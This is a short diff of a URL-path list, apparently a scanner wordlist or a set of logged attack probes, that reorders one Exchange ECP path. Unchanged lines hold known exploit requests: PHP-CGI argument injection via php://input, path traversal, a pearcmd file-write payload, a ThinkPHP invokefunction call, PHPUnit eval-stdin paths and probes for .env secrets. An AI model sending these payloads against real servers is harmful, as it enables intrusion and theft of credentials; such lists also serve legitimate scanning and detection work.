@@ -343,6 +343,7 @@ configuration/.env
 openapi.json
 .env.txt
 ?%ADd+allow_url_include%3d1+%ADd+auto_prepend_file%3dphp://input
+ecp/Current/exporttool/microsoft.exchange.ediscovery.exporttool.application
 hello.world?%ADd+allow_url_include%3d1+%ADd+auto_prepend_file%3dphp://input
 index.php?-d+allow_url_include%3don+-d+auto_prepend_file%3dphp%3a//input
 test.hello?%25ADd+allow_url_include%3D1+%25ADd+auto_prepend_file%3Dphp://input
@@ -366,7 +367,6 @@ crm/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php
 demo/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php
 docker-compose.prod.yml
 downloads/
-ecp/Current/exporttool/microsoft.exchange.ediscovery.exporttool.application
 index.php?lang=../../../../../../../../tmp/index1
 index.php?lang=../../../../../../../../usr/local/lib/php/pearcmd&+config-create+/&/<?echo(md5("hi"));?>+/tmp/index1.php
 index.php?s=/index/\think\app/invokefunction&function=call_user_func_array&vars[0]=md5&vars[1][]=Hello
